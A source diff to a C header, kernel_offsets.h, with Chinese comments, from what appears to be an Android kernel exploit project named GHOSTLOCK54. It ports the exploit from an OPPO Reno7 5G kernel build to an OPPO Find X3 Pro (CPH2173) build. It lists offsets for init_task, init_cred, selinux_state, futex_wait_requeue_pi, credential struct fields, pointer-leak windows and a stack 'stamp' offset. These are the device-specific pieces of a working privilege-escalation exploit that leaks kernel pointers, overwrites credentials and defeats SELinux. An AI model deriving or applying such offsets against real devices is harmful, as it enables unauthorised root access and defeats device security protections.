@@ -1,6 +1,6 @@
 /* kernel_offsets.h - 所有随内核构建变化的偏移（唯一需要随内核修改的文件）
  *
- * 目标内核: 5.4.254-qgki-gaa96eae94d32 (OPPO Reno7 5G / PFJM10 / sm7325)
+ * 目标内核: 5.4.254-qgki-g6a44713e0429 (OPPO Find X3 Pro / CPH2173 / sm8350)
  * 换内核（同 5.4.x、不同 hash）时只改本文件。
  *
  * 推导方法:
@@ -18,7 +18,7 @@
 #include <stdint.h>
 
 /* ---------------- 1. 目标内核标识 ---------------- */
-#define KERNEL_VERSION_STR "5.4.254-qgki-gaa96eae94d32"
+#define KERNEL_VERSION_STR "5.4.254-qgki-g6a44713e0429"
 
 /* ---------------- 2. 链接地址 / KASLR ---------------- */
 #define LINK_TEXT              UINT64_C(0xffffffc010080000)
@@ -26,14 +26,14 @@
 #define TEXT_BASE_OFFSET       UINT64_C(0x80000)   /* text base 修正偏移 */
 
 /* ---------------- 3. 符号偏移（相对 _text） ---------------- */
-#define OFF_INIT_TASK              UINT64_C(0x2ca2800)  /* init_task */
-#define OFF_INIT_CRED              UINT64_C(0x2caf850)  /* init_cred */
-#define OFF_SELINUX_STATE          UINT64_C(0x2f07000)  /* selinux_state */
-#define OFF_LOG_BUF                UINT64_C(0x2f1e0b4)  /* __log_buf */
-#define OFF_TASK_STATE             UINT64_C(0x593324)   /* task_state (函数) */
-#define OFF_FUTEX_WAIT_REQUEUE_PI  UINT64_C(0x358d64)   /* futex_wait_requeue_pi */
-#define OFF_SEL_READ_ENFORCE       UINT64_C(0x70ccec)   /* sel_read_enforce$hash */
-#define OFF_KALLSYMS_LOOKUP_NAME   UINT64_C(0x368354)   /* kallsyms_lookup_name */
+#define OFF_INIT_TASK              UINT64_C(0x2c74000)  /* init_task */
+#define OFF_INIT_CRED              UINT64_C(0x2c808b0)  /* init_cred */
+#define OFF_SELINUX_STATE          UINT64_C(0x2ef7000)  /* selinux_state */
+#define OFF_LOG_BUF                UINT64_C(0x2f0e1bc)  /* __log_buf */
+#define OFF_TASK_STATE             UINT64_C(0x5c70ec)   /* task_state (函数) */
+#define OFF_FUTEX_WAIT_REQUEUE_PI  UINT64_C(0x34fa20)   /* futex_wait_requeue_pi */
+#define OFF_SEL_READ_ENFORCE       UINT64_C(0x75b4e0)   /* sel_read_enforce$hash */
+#define OFF_KALLSYMS_LOOKUP_NAME   UINT64_C(0x360d20)   /* kallsyms_lookup_name */
 
 /* ---------------- 4. 结构体偏移 ---------------- */
 #define TASK_REAL_CRED_OFF         UINT64_C(0x800)  /* task_struct->real_cred */
@@ -52,18 +52,22 @@
 }
 
 /* ---------------- 6. leak 代码窗口（相对函数起始） ---------------- */
-#define LEAK_TASK_WIN_END          UINT64_C(0x720)
+#define LEAK_TASK_WIN_END          UINT64_C(0x328)
 #define LEAK_TASK_REG_SPLIT        UINT64_C(0x24)
 #define LEAK_CRED_WIN_START        UINT64_C(0x94)
-#define LEAK_CRED_WIN_END          UINT64_C(0x350)
+#define LEAK_CRED_WIN_END          UINT64_C(0x3e0)
 #define LEAK_WAITER_WIN_START      UINT64_C(0x80)
 #define LEAK_WAITER_WIN_END        UINT64_C(0x380)
 #define LEAK_WAITER_SP_OFF         UINT64_C(0x230)
-#define LEAK_SELINUX_WIN_START     UINT64_C(0x54)
+#define LEAK_SELINUX_WIN_START     UINT64_C(0x58)
 #define LEAK_SELINUX_WIN_END       UINT64_C(0x5c)
 #define LEAK_PAGE_MASK             UINT64_C(0xfff)
 
 /* ---------------- 7. waiter 栈偏移 ---------------- */
 #define WAITER_FROM_SYSCALL_SP     UINT64_C(0x1d8)
+
+/* restore_fpsimd_context local vregs -> futex_wait_requeue_pi waiter.
+ * CPH2173: waiter is at E-0x238, vregs at E-0x380, so stamp at vregs+0x148. */
+#define STAMP_VREGS_OFF            UINT64_C(0x148)
 
 #endif /* GHOSTLOCK54_KERNEL_OFFSETS_H */
